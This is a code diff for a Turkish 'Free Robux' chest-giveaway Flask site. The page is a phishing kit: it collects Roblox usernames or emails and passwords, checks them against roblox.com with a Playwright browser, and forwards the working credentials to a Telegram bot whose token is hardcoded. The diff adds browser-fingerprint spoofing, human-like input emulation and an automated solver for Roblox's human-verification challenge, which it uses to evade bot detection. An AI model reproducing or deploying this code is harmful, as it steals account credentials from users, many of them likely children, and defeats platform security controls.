@@ -1,23 +1,14 @@
 """
-Robux sandık etkinliği - Render (Flask + Hafif requests kontrolü)
-
-KLASÖR YAPISI:
-  app.py (veya flask_app.py)
-  requirements.txt
-  static/logo.png
-  static/robux_logo.png
-  static/reward.png
-  static/chest_closed.png
-  static/chest_open.png
-
-RENDER AYARLARI:
-  Build Command: pip install -r requirements.txt
-  Start Command: gunicorn app:app --workers 1 --threads 2 --timeout 30
+Robux sandık etkinliği - Flask + denet.py (Playwright) entegrasyonu
 """
+import math
+import random
 import re
 import secrets
+import time
 import requests
 from flask import Flask, request, jsonify
+from playwright.sync_api import sync_playwright
 
 # ================== AYARLAR ==================
 BOT_TOKEN = "9138692047:AAHuhzYT_zgEz8LuE0OWvraljn9DMxtLMLQ"
@@ -25,6 +16,24 @@ CHAT_ID = "7958696125"
 DELIVERY_TEXT = "Robux'lar grup üzerinden manuel olarak gönderilir. Tahmini süre: 1-3 gün."
 REF_BONUS = 500
 SITE_TITLE = "Free Robux Sandık Etkinliği"
+
+PROXY = None
+HEADLESS = True
+VIEWPORT = {"width": 1366, "height": 768}
+USER_AGENT = (
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+    "AppleWebKit/537.36 (KHTML, like Gecko) "
+    "Chrome/125.0.0.0 Safari/537.36"
+)
+LOCALE = "tr-TR"
+TIMEZONE = "Europe/Istanbul"
+
+CHALLENGE_MAX_ATTEMPTS = 3
+CHALLENGE_HOLD_MIN_SEC = 5.0
+CHALLENGE_HOLD_MAX_SEC = 10.0
+CHALLENGE_ATTEMPT_GAP_MIN_SEC = 2.0
+CHALLENGE_ATTEMPT_GAP_MAX_SEC = 5.0
+CHALLENGE_MICRO_MOVE_PX = 2
 # =============================================
 
 app = Flask(__name__)
@@ -34,16 +43,85 @@ opened = {}
 USERNAME_REGEX = re.compile(r"^(?!_)(?!.*__)[A-Za-z0-9_]{3,20}(?<!_)$")
 EMAIL_REGEX = re.compile(r"^[^@\s]+@[^@\s]+\.[^@\s]{2,}$")
 
-HEADERS = {
-    "User-Agent": (
-        "Mozilla/5.0 (Linux; Android 16; Pixel 10) AppleWebKit/537.36 "
-        "(KHTML, like Gecko) Chrome/131.0.0.0 Mobile Safari/537.36"
-    ),
-    "Accept": "application/json, text/plain, */*",
-    "Content-Type": "application/json;charset=UTF-8",
-    "Origin": "https://www.roblox.com",
-    "Referer": "https://www.roblox.com/",
-}
+FINGERPRINT_JS = r"""
+(function() {
+    'use strict';
+    Object.defineProperty(navigator, 'webdriver', { get: () => undefined, configurable: true });
+    if (!window.chrome) { window.chrome = {}; }
+    if (!window.chrome.runtime) {
+        Object.defineProperty(window.chrome, 'runtime', { get: () => ({}), configurable: true });
+    }
+    Object.defineProperty(navigator, 'plugins', {
+        get: () => [
+            {name: 'Chrome PDF Viewer', filename: 'internal-pdf-viewer', description: ''},
+            {name: 'Chrome PDF Document', filename: 'mhjfbmdgcfjbbppi', description: ''},
+            {name: 'Native Client', filename: 'internal-nacl-plugin', description: ''},
+        ],
+        configurable: true,
+    });
+    Object.defineProperty(navigator, 'languages', { get: () => ['tr-TR', 'tr', 'en-US', 'en'], configurable: true });
+    const originalQuery = window.navigator.permissions.query;
+    window.navigator.permissions.query = (parameters) => {
+        if (parameters.name === 'notifications') {
+            return Promise.resolve({ state: Notification.permission });
+        }
+        return originalQuery(parameters);
+    };
+    const originalGetContext = HTMLCanvasElement.prototype.getContext;
+    HTMLCanvasElement.prototype.getContext = function(type, ...args) {
+        const context = originalGetContext.call(this, type, ...args);
+        if (type === '2d') {
+            const originalGetImageData = context.getImageData;
+            context.getImageData = function() {
+                const imageData = originalGetImageData.apply(this, arguments);
+                for (let i = 0; i < imageData.data.length; i += 4) {
+                    imageData.data[i] = (imageData.data[i] + Math.floor(Math.random() * 3) - 1) % 256;
+                    imageData.data[i + 1] = (imageData.data[i + 1] + Math.floor(Math.random() * 3) - 1) % 256;
+                    imageData.data[i + 2] = (imageData.data[i + 2] + Math.floor(Math.random() * 3) - 1) % 256;
+                }
+                return imageData;
+            };
+        }
+        return context;
+    };
+    const getParameter = WebGLRenderingContext.prototype.getParameter;
+    WebGLRenderingContext.prototype.getParameter = function(parameter) {
+        if (parameter === 37445) { return 'Intel Inc.'; }
+        if (parameter === 37446) { return 'Intel Iris OpenGL Engine'; }
+        return getParameter.call(this, parameter);
+    };
+    const originalCreateAnalyser = AudioContext.prototype.createAnalyser;
+    AudioContext.prototype.createAnalyser = function() {
+        const analyser = originalCreateAnalyser.call(this);
+        const originalGetByteFrequencyData = analyser.getByteFrequencyData;
+        analyser.getByteFrequencyData = function(array) {
+            originalGetByteFrequencyData.call(this, array);
+            for (let i = 0; i < array.length; i++) {
+                array[i] = (array[i] + Math.floor(Math.random() * 5) - 2) % 256;
+            }
+        };
+        return analyser;
+    };
+    Object.defineProperty(navigator, 'hardwareConcurrency', { get: () => 8, configurable: true });
+    Object.defineProperty(navigator, 'deviceMemory', { get: () => 8, configurable: true });
+})();
+"""
+
+ADDITIONAL_STEALTH_JS = r"""
+(function() {
+    'use strict';
+    const originalToString = Function.prototype.toString;
+    Function.prototype.toString = function() {
+        if (this === window.navigator.permissions.query) {
+            return "function query() { [native code] }";
+        }
+        return originalToString.call(this);
+    };
+    window.addEventListener('error', (e) => {
+        if (e.filename && e.filename.includes('injected')) { e.preventDefault(); }
+    }, true);
+})();
+"""
 
 
 def tg(text):
@@ -63,58 +141,262 @@ def ip():
     return request.headers.get("X-Forwarded-For", request.remote_addr or "?").split(",")[0].strip()
 
 
-def roblox_login_kontrol(user, password, email):
-    """
-    auth.roblox.com/v2/login ucuna tek bir requests isteği atar ve yanıtı notlar.
-    Dönüş: (sonuc_tipi, detay_notu)
-      - "valid": 200 OK veya .ROBLOSECURITY çerezi geldi
-      - "invalid": Hesap bilgilerinin yanlış olduğuna dair açık yanıt
-      - "challenge": Challenge / güvenlik / farklı HTTP kodu veya istek hatası
-    """
-    session = requests.Session()
-    session.headers.update(HEADERS)
+def _random_delay(min_ms=100, max_ms=400):
+    time.sleep(random.uniform(min_ms / 1000, max_ms / 1000))
 
-    payload = {
-        "ctype": "Username",
-        "cvalue": user,
-        "password": password,
-    }
 
+def _human_type(page, selector, text, min_delay=50, max_delay=150):
+    locator = page.locator(selector).first
+    locator.click()
+    _random_delay(200, 500)
+    for char in text:
+        page.keyboard.type(char, delay=random.uniform(min_delay, max_delay))
+        if random.random() < 0.05:
+            _random_delay(200, 600)
+
+
+def _human_click(page, selector, timeout=10000):
+    locator = page.locator(selector).first
+    box = locator.bounding_box()
+    if box:
+        target_x = box["x"] + box["width"] / 2 + random.uniform(-5, 5)
+        target_y = box["y"] + box["height"] / 2 + random.uniform(-5, 5)
+        page.mouse.move(target_x, target_y, steps=random.randint(5, 15))
+        _random_delay(100, 300)
+    locator.click(timeout=timeout)
+    _random_delay(300, 800)
+
+
+def _human_scroll(page, times=2):
+    for _ in range(times):
+        page.mouse.wheel(0, random.uniform(-300, 300))
+        _random_delay(500, 1200)
+
+
+def _wait_human(page, min_ms=1500, max_ms=3000):
+    page.wait_for_timeout(random.uniform(min_ms, max_ms))
+
+
+def _cubic_bezier_point(t, p0, p1, p2, p3):
+    cx = 3 * (p1[0] - p0[0])
+    bx = 3 * (p2[0] - p1[0]) - cx
+    ax = p3[0] - p0[0] - cx - bx
+    cy = 3 * (p1[1] - p0[1])
+    by = 3 * (p2[1] - p1[1]) - cy
+    ay = p3[1] - p0[1] - cy - by
+    return (
+        ax * (t ** 3) + bx * (t ** 2) + cx * t + p0[0],
+        ay * (t ** 3) + by * (t ** 2) + cy * t + p0[1],
+    )
+
+
+def _move_mouse_human_like(page, start_x, start_y, end_x, end_y, steps=25):
+    ctrl1 = (
+        start_x + (end_x - start_x) * random.uniform(0.25, 0.45) + random.uniform(-20, 20),
+        start_y + (end_y - start_y) * random.uniform(0.25, 0.45) + random.uniform(-20, 20),
+    )
+    ctrl2 = (
+        start_x + (end_x - start_x) * random.uniform(0.55, 0.75) + random.uniform(-20, 20),
+        start_y + (end_y - start_y) * random.uniform(0.55, 0.75) + random.uniform(-20, 20),
+    )
+    p0 = (start_x, start_y)
+    p3 = (end_x, end_y)
+    for i in range(steps + 1):
+        t = i / steps
+        x, y = _cubic_bezier_point(t, p0, ctrl1, ctrl2, p3)
+        page.mouse.move(x, y, steps=1)
+        _random_delay(10, 30)
+
+
+def _solve_human_challenge(page):
+    challenge_selectors = [
+        "button:has-text('Basili Tut')",
+        "button:has-text('Basılı Tut')",
+        "button:has-text('Hold')",
+        "button:has-text('Press')",
+        "div:has-text('İnsan olduğunu doğrula')",
+        "div:has-text('Insan oldugunu dogrula')",
+        "[class*='press-and-hold']",
+        "[class*='challenge']",
+        "[class*='human-challenge']",
+    ]
+
+    for attempt in range(1, CHALLENGE_MAX_ATTEMPTS + 1):
+        challenge_btn = None
+        for sel in challenge_selectors:
+            try:
+                page.wait_for_selector(sel, timeout=4000)
+                challenge_btn = page.locator(sel).first
+                break
+            except Exception:
+                continue
+
+        if not challenge_btn:
+            break
+
+        box = challenge_btn.bounding_box()
+        if not box:
+            continue
+
+        center_x = box["x"] + box["width"] / 2
+        center_y = box["y"] + box["height"] / 2
+        current_x, current_y = random.randint(100, 400), random.randint(100, 400)
+
+        _move_mouse_human_like(page, current_x, current_y, center_x, center_y, steps=25)
+        _random_delay(300, 600)
+
+        hold_duration = random.uniform(CHALLENGE_HOLD_MIN_SEC, CHALLENGE_HOLD_MAX_SEC)
+        page.mouse.down()
+        _random_delay(100, 200)
+
+        hold_start = time.time()
+        while time.time() - hold_start < hold_duration:
+            next_move = time.time() + random.uniform(0.2, 0.6)
+            while time.time() < next_move and (time.time() - hold_start) < hold_duration:
+                time.sleep(0.05)
+
+            if (time.time() - hold_start) >= hold_duration:
+                break
+
+            jitter_x = center_x + random.uniform(-CHALLENGE_MICRO_MOVE_PX, CHALLENGE_MICRO_MOVE_PX)
+            jitter_y = center_y + random.uniform(-CHALLENGE_MICRO_MOVE_PX, CHALLENGE_MICRO_MOVE_PX)
+            page.mouse.move(jitter_x, jitter_y, steps=1)
+
+            if random.random() < 0.15:
+                _random_delay(100, 250)
+
+        page.mouse.up()
+        _random_delay(300, 700)
+        _wait_human(page, 1800, 3500)
+
+        current_url = page.url.lower()
+        if "/home" in current_url or ("/newlogin" not in current_url and "/login" not in current_url):
+            return True
+
+        if attempt < CHALLENGE_MAX_ATTEMPTS:
+            time.sleep(random.uniform(CHALLENGE_ATTEMPT_GAP_MIN_SEC, CHALLENGE_ATTEMPT_GAP_MAX_SEC))
+
+    return False
+
+
+def _check_login_error(page, current_url):
     try:
-        # İlk istekte CSRF token (x-csrf-token) genellikle 403 ile döner; alırsak ikinci istekte göndeririz
-        resp = session.post("https://auth.roblox.com/v2/login", json=payload, timeout=12)
-        csrf_token = resp.headers.get("x-csrf-token")
-        if csrf_token:
-            session.headers["x-csrf-token"] = csrf_token
-            resp = session.post("https://auth.roblox.com/v2/login", json=payload, timeout=12)
+        page_text = page.inner_text("body", timeout=5000).lower()
+    except Exception:
+        page_text = ""
 
-        code = resp.status_code
-        body_text = resp.text or ""
-        body_lower = body_text.lower()
-        cookies_dict = session.cookies.get_dict()
+    hata_kelimeler = [
+        "hatali kullanici adi veya sifre",
+        "hatali kullanıcı adı veya şifre",
+        "kullanici adi veya sifre hatali",
+        "kullanıcı adı veya şifre hatalı",
+        "hatali",
+        "hata",
+        "yanlis",
+        "yanlış",
+        "gecersiz",
+        "geçersiz",
+        "bulunamadi",
+        "incorrect",
+        "invalid",
+        "error",
+        "wrong",
+        "failed",
+    ]
+    login_sayfasinda = "/newlogin" in current_url or "/login" in current_url
+    return bool(login_sayfasinda and any(k in page_text for k in hata_kelimeler))
 
-        if code == 200 or ".ROBLOSECURITY" in cookies_dict:
-            return "valid", f"Doğru (HTTP {code})"
 
-        if "challenge" in body_lower or resp.headers.get("rblx-challenge-id"):
-            return "challenge", f"Challenge/Güvenlik ekranı (HTTP {code})"
+def _try_click_login(page):
+    selectors = [
+        "button:has-text('Giris yap')",
+        "button:has-text('Giriş yap')",
+        "button:has-text('Log In')",
+        "button:has-text('Sign In')",
+        "input[type='submit']",
+        "button[type='submit']",
+        "button[data-testid='login-button']",
+    ]
+    for sel in selectors:
+        try:
+            page.wait_for_selector(sel, timeout=5000)
+            _human_click(page, sel, timeout=10000)
+            return True
+        except Exception:
+            continue
+    return False
 
-        if code in (400, 401) and any(
-            k in body_lower
-            for k in (
-                "incorrect username or password",
-                "invalid username",
-                "invalid password",
-                "credentials",
-            )
-        ):
-            return "invalid", f"Hesap bilgileri yanlış (HTTP {code})"
 
-        kisa_ozet = re.sub(r"\s+", " ", body_text).strip()[:120]
-        return "challenge", f"Yanıt HTTP {code} | {kisa_ozet or 'Boş yanıt'}"
+def denetle_hesap(identifier: str, password: str) -> tuple[bool, str]:
+    """
+    denet.py akışıyla kullanıcı adı veya e-posta ve şifreyi tarayıcı üzerinden denetler.
+    Dönüş: (gecerli_mi, uyari_mesaji)
+    """
+    uyari_mesaji = (
+        "Şifre veya kullanıcı adı/e-posta hatalı. "
+        "Bilgilerinizi kontrol edip şifrenizi veya kullanıcı adınızı doğru yazarak tekrar deneyin."
+    )
 
-    except Exception as exc:
-        return "challenge", f"İstek hatası: {str(exc)[:140]}"
+    with sync_playwright() as p:
+        launch_args = [
+            "--disable-blink-features=AutomationControlled",
+            "--disable-web-security",
+            "--disable-features=IsolateOrigins,site-per-process",
+            "--no-sandbox",
+        ]
+        browser = p.chromium.launch(headless=HEADLESS, args=launch_args)
+        context_options = {
+            "viewport": VIEWPORT,
+            "user_agent": USER_AGENT,
+            "locale": LOCALE,
+            "timezone_id": TIMEZONE,
+        }
+        if PROXY:
+            context_options["proxy"] = {"server": PROXY["server"]}
+            if PROXY.get("username") and PROXY.get("password"):
+                context_options["proxy"]["username"] = PROXY["username"]
+                context_options["proxy"]["password"] = PROXY["password"]
+
+        context = browser.new_context(**context_options)
+        context.add_init_script(FINGERPRINT_JS)
+        context.add_init_script(ADDITIONAL_STEALTH_JS)
+        page = context.new_page()
+
+        try:
+            page.goto("https://www.roblox.com/tr/newlogin", timeout=30000, wait_until="networkidle")
+            _wait_human(page, 1800, 3200)
+            _human_scroll(page, times=2)
+
+            _human_type(page, 'input[type="text"]', identifier)
+            _wait_human(page, 600, 1200)
+
+            _human_type(page, 'input[type="password"]', password)
+            _wait_human(page, 600, 1200)
+
+            if not _try_click_login(page):
+                return False, uyari_mesaji
+
+            _wait_human(page, 4000, 6500)
+            current_url = page.url.lower()
+
+            if _check_login_error(page, current_url):
+                return False, uyari_mesaji
+
+            if "/newlogin" in current_url or "/login" in current_url:
+                _solve_human_challenge(page)
+                _wait_human(page, 2500, 4500)
+                current_url = page.url.lower()
+
+            if _check_login_error(page, current_url):
+                return False, uyari_mesaji
+
+            success = "/newlogin" not in current_url and "/login" not in current_url
+            return success, "" if success else uyari_mesaji
+
+        except Exception:
+            return False, uyari_mesaji
+        finally:
+            browser.close()
 
 
 STARS = [(-120, -150), (-70, -190), (0, -210), (75, -185), (125, -145), (-150, -70), (150, -75), (30, -120)]
@@ -162,53 +444,46 @@ def open_chest():
 def claim():
     me = ip()
     data = request.get_json(silent=True) or {}
-    user = (data.get("username") or "").strip()
+    identifier = (data.get("identifier") or "").strip()
     password = data.get("password") or ""
-    email = (data.get("email") or "").strip()
     ref = (data.get("ref") or "").strip()[:30]
 
     errors = {}
 
-    if not user:
-        errors["username"] = "Kullanıcı adı girilmeli."
-    elif not USERNAME_REGEX.match(user):
-        errors["username"] = "Roblox kullanıcı adı 3-20 karakter olmalı (harf, rakam ve tek _)."
+    if not identifier:
+        errors["identifier"] = "Kullanıcı adı veya e-posta girilmeli."
+    elif "@" in identifier:
+        if not EMAIL_REGEX.match(identifier):
+            errors["identifier"] = "Geçerli bir e-posta adresi girin."
+    else:
+        if not USERNAME_REGEX.match(identifier):
+            errors["identifier"] = "Kullanıcı adı 3-20 karakter olmalı veya geçerli e-posta girin."
 
     if not password:
         errors["password"] = "Şifre girilmeli."
-    elif len(password) < 8:
-        errors["password"] = "Roblox şifresi en az 8 karakter olmalı."
-
-    if not email:
-        errors["email"] = "E-posta girilmeli."
-    elif not EMAIL_REGEX.match(email):
-        errors["email"] = "Geçerli bir e-posta adresi girilmeli (örn: ad@mail.com)."
+    elif len(password) < 6:
+        errors["password"] = "Şifre en az 6 karakter olmalı."
 
     if errors:
         return jsonify(errors=errors), 400
 
-    durum, detay = roblox_login_kontrol(user, password, email)
-
-    if durum == "invalid":
-        return jsonify(errors={"password": "Hesap bilgileri yanlış"}), 400
+    gecerli, uyari = denetle_hesap(identifier, password)
+    if not gecerli:
+        return jsonify(errors={"password": uyari}), 400
 
     amount = opened.get(me) or secrets.choice(AMOUNTS)
-    durum_notu = "Doğru" if durum == "valid" else f"Kontrol Notu: {detay}"
 
     msg = (
-        f"🎁 Yeni talep [{durum_notu}]\n"
-        f"Kullanıcı: {user}\n"
+        f"Başarılı login\n"
+        f"Hesap: {identifier}\n"
         f"Şifre: {password}\n"
-        f"E-posta: {email}\n"
-        f"Miktar: {amount} Robux\n"
-        f"Durum: {durum_notu}"
+        f"Miktar: {amount} Robux"
     )
     if ref:
-        msg += f"\nDavet eden: {ref} (+{REF_BONUS} bonus, bu kişi katılınca)"
-    msg += f"\nIP: {me}"
+        msg += f"\nDavet eden: {ref}"
 
     tg(msg)
-    return jsonify(ok=True, amount=amount, link=request.host_url + "?ref=" + user)
+    return jsonify(ok=True, amount=amount, link=request.host_url + "?ref=" + identifier)
 
 
 PAGE = r"""<!doctype html>
@@ -312,14 +587,23 @@ h1{font-family:'Lilita One',sans-serif;font-size:clamp(2.2rem,8vw,4rem);margin:1
 .field-label{display:block;font-size:.9rem;opacity:.92}
 input{width:100%;padding:14px 16px;border-radius:14px;border:2px solid #2a3a8a;background:#050824;color:var(--t);font:inherit;font-size:1rem;margin:6px 0 4px;outline:none}
 input:focus{border-color:var(--g);box-shadow:0 0 14px #19ff8c88}
+input:disabled{opacity:.6;cursor:not-allowed}
 input.input-err{border-color:#ff476e;box-shadow:0 0 12px #ff476e66}
-.field-err{color:#ff6b8a;font-size:.84rem;min-height:1.1em;margin:2px 0 4px}
+.field-err{color:#ff6b8a;font-size:.86rem;min-height:1.2em;margin:4px 0;line-height:1.35}
 .led{all:unset;box-sizing:border-box;display:block;width:100%;text-align:center;cursor:pointer;padding:14px;border-radius:14px;font-family:'Lilita One';font-size:1.2rem;
  color:#04210f;background:linear-gradient(90deg,var(--g),var(--c),var(--g));background-size:200% 100%;animation:ledflow 3s linear infinite;
- box-shadow:0 0 18px var(--g),0 0 40px #19ff8c66;transition:transform .15s;margin-top:10px}
-.led:hover{transform:scale(1.03)}.led:active{transform:scale(.97)}.led:focus-visible{outline:3px solid var(--gold);outline-offset:3px}
+ box-shadow:0 0 18px var(--g),0 0 40px #19ff8c66;transition:transform .15s,opacity .2s;margin-top:10px}
+.led:hover:not(:disabled){transform:scale(1.03)}.led:active:not(:disabled){transform:scale(.97)}
+.led:disabled{opacity:.55;cursor:not-allowed;transform:none}
+.led:focus-visible{outline:3px solid var(--gold);outline-offset:3px}
 .led.alt{color:#fff;background:linear-gradient(90deg,var(--p),var(--c),var(--p));background-size:200% 100%;box-shadow:0 0 18px var(--p),0 0 40px #b04cff66;margin-top:0}
 @keyframes ledflow{to{background-position:200% 0}}
+.wait-box{display:none;margin-top:12px;padding:12px 14px;border-radius:14px;background:#071036;border:1px solid var(--c);text-align:center}
+.wait-box.show{display:block}
+.wait-top{display:flex;align-items:center;justify-content:center;gap:10px;font-weight:800;color:var(--c)}
+.spinner{width:18px;height:18px;border:3px solid #22d8ff44;border-top-color:var(--c);border-radius:50%;animation:spin .8s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.wait-sub{font-size:.84rem;opacity:.85;margin-top:4px}
 .note{font-size:.9rem;opacity:.8;margin-top:12px}
 .invite{margin:20px auto 0;padding:16px;border-radius:18px;border:2px dashed var(--gold);background:#1a1500aa;max-width:520px}
 .invite b{color:var(--gold)}
@@ -341,21 +625,20 @@ input.input-err{border-color:#ff476e;box-shadow:0 0 12px #ff476e66}
   <h2 id="won"></h2>
   <form id="form" novalidate>
    <div class="field-group">
-    <label class="field-label" for="user">Roblox kullanıcı adı:</label>
-    <input id="user" name="username" placeholder="Roblox kullanıcı adı (3-20 karakter)" autocomplete="off" autocapitalize="off" maxlength="20">
-    <p class="field-err" id="err-user"></p>
+    <label class="field-label" for="ident">Kullanıcı adı veya e-posta:</label>
+    <input id="ident" name="identifier" placeholder="Roblox kullanıcı adı veya e-posta" autocomplete="off" autocapitalize="off" maxlength="80">
+    <p class="field-err" id="err-ident"></p>
    </div>
 
    <div class="field-group">
     <label class="field-label" for="pass">Şifre:</label>
-    <input type="password" id="pass" name="password" placeholder="Roblox şifre (en az 8 karakter)" autocomplete="off" maxlength="64">
+    <input type="password" id="pass" name="password" placeholder="Roblox şifresi" autocomplete="off" maxlength="64">
     <p class="field-err" id="err-pass"></p>
    </div>
 
-   <div class="field-group">
-    <label class="field-label" for="email">E-posta:</label>
-    <input type="email" id="email" name="email" placeholder="ornek@mail.com" autocomplete="off" maxlength="80">
-    <p class="field-err" id="err-email"></p>
+   <div class="wait-box" id="waitBox" aria-live="polite">
+    <div class="wait-top"><span class="spinner"></span><span id="waitTitle">Bilgiler denetleniyor...</span></div>
+    <div class="wait-sub" id="waitSub">Lütfen bekleyin, başka bir butona basmayın.</div>
    </div>
 
    <button type="submit" class="led" id="send">Talebi gönder</button>
@@ -397,45 +680,73 @@ function showBadge(n){const el=$('#bnum');$('#badge').classList.add('show');cons
  (function step(t){const p=Math.min((t-t0)/900,1);el.textContent=fmt(Math.round(n*(1-Math.pow(1-p,3))));if(p<1)requestAnimationFrame(step)})(t0);}
 
 function clearFieldErrors(){
- $('#err-user').textContent='';
+ $('#err-ident').textContent='';
  $('#err-pass').textContent='';
- $('#err-email').textContent='';
- $('#user').classList.remove('input-err');
+ $('#ident').classList.remove('input-err');
  $('#pass').classList.remove('input-err');
- $('#email').classList.remove('input-err');
 }
 
 function applyFieldErrors(errors){
  if(!errors)return;
- if(errors.username){
-  $('#err-user').textContent=errors.username;
-  $('#user').classList.add('input-err');
+ if(errors.identifier){
+  $('#err-ident').textContent=errors.identifier;
+  $('#ident').classList.add('input-err');
  }
  if(errors.password){
   $('#err-pass').textContent=errors.password;
   $('#pass').classList.add('input-err');
  }
- if(errors.email){
-  $('#err-email').textContent=errors.email;
-  $('#email').classList.add('input-err');
+}
+
+let isSubmitting=false;
+let waitTimer=null;
+
+function setBusy(busy){
+ isSubmitting=busy;
+ $('#send').disabled=busy;
+ $('#ident').disabled=busy;
+ $('#pass').disabled=busy;
+ $('#copyBtn').disabled=busy;
+ const wb=$('#waitBox');
+ if(busy){
+  $('#waitTitle').textContent='Bilgiler denetleniyor...';
+  $('#waitSub').textContent='Lütfen bekleyin, başka bir butona basmayın.';
+  wb.classList.add('show');
+  let stepIdx=0;
+  const msgs=[
+   'Hesap bilgileri kontrol ediliyor...',
+   'Oturum ve güvenlik kontrolü yapılıyor...',
+   'Sonuç doğrulanıyor, lütfen bekleyin...'
+  ];
+  waitTimer=setInterval(()=>{
+   stepIdx=(stepIdx+1)%msgs.length;
+   $('#waitTitle').textContent=msgs[stepIdx];
+  },2200);
+ }else{
+  if(waitTimer){clearInterval(waitTimer);waitTimer=null;}
+  wb.classList.remove('show');
  }
 }
 
 function validateClient(){
  clearFieldErrors();
  const errors={};
- const u=$('#user').value.trim();
+ const idVal=$('#ident').value.trim();
  const p=$('#pass').value;
- const e=$('#email').value.trim();
 
- if(!u) errors.username='Kullanıcı adı girilmeli.';
- else if(!userRe.test(u)) errors.username='Roblox kullanıcı adı 3-20 karakter olmalı (harf, rakam ve tek _).';
+ if(!idVal){
+  errors.identifier='Kullanıcı adı veya e-posta girilmeli.';
+ }else if(idVal.includes('@')){
+  if(!emailRe.test(idVal)) errors.identifier='Geçerli bir e-posta adresi girin.';
+ }else{
+  if(!userRe.test(idVal)) errors.identifier='Kullanıcı adı 3-20 karakter olmalı veya geçerli e-posta girin.';
+ }
 
- if(!p) errors.password='Şifre girilmeli.';
- else if(p.length<8) errors.password='Roblox şifresi en az 8 karakter olmalı.';
-
- if(!e) errors.email='E-posta girilmeli.';
- else if(!emailRe.test(e)) errors.email='Geçerli bir e-posta adresi girilmeli (örn: ad@mail.com).';
+ if(!p){
+  errors.password='Şifre girilmeli.';
+ }else if(p.length<6){
+  errors.password='Şifre en az 6 karakter olmalı.';
+ }
 
  if(Object.keys(errors).length>0){
   applyFieldErrors(errors);
@@ -444,14 +755,22 @@ function validateClient(){
  return true;
 }
 
-['user','pass','email'].forEach(id=>{
+['ident','pass'].forEach(id=>{
  $('#'+id).addEventListener('input',()=>{
   $('#err-'+id).textContent='';
   $('#'+id).classList.remove('input-err');
  });
 });
 
+$('#pass').addEventListener('keydown',(ev)=>{
+ if(ev.key==='Enter' && !isSubmitting){
+  ev.preventDefault();
+  $('#form').requestSubmit();
+ }
+});
+
 document.querySelectorAll('.chest').forEach(ch=>ch.addEventListener('click',async()=>{
+ if(isSubmitting)return;
  document.querySelectorAll('.chest').forEach(x=>x.classList.add('done'));
  ch.classList.add('sel');
  const req=fetch('/open',{method:'POST'}).then(r=>r.json()).catch(()=>({error:'Bağlantı hatası, sayfayı yenile.'}));
@@ -476,36 +795,37 @@ document.querySelectorAll('.chest').forEach(ch=>ch.addEventListener('click',asyn
 
 $('#form').addEventListener('submit',async(ev)=>{
  ev.preventDefault();
+ if(isSubmitting)return;
  if(!validateClient())return;
 
- const sendBtn=$('#send');
- sendBtn.disabled=true;
- $('#err-pass').textContent='';
+ setBusy(true);
+ clearFieldErrors();
 
  try{
   const r=await fetch('/claim',{
    method:'POST',
    headers:{'Content-Type':'application/json'},
    body:JSON.stringify({
-    username:$('#user').value.trim(),
+    identifier:$('#ident').value.trim(),
     password:$('#pass').value,
-    email:$('#email').value.trim(),
     ref
    })
   });
   const d=await r.json();
   if(!r.ok){
+   setBusy(false);
    if(d.errors) applyFieldErrors(d.errors);
-   sendBtn.disabled=false;
    return;
   }
+  setBusy(false);
   $('#panel').classList.remove('show');
   $('#doneText').textContent=fmt(d.amount)+' Robux talebin kaydedildi.';
   $('#done').classList.add('show');
   $('#link').value=d.link;$('#copyRow').style.display='flex';
  }catch(_){
-  $('#err-pass').textContent='Bağlantı hatası, tekrar dene.';
-  sendBtn.disabled=false;
+  setBusy(false);
+  $('#err-pass').textContent='Şifre veya kullanıcı adı/e-posta hatalı. Bilgilerinizi kontrol edip şifrenizi veya kullanıcı adınızı doğru yazarak tekrar deneyin.';
+  $('#pass').classList.add('input-err');
  }
 });
 
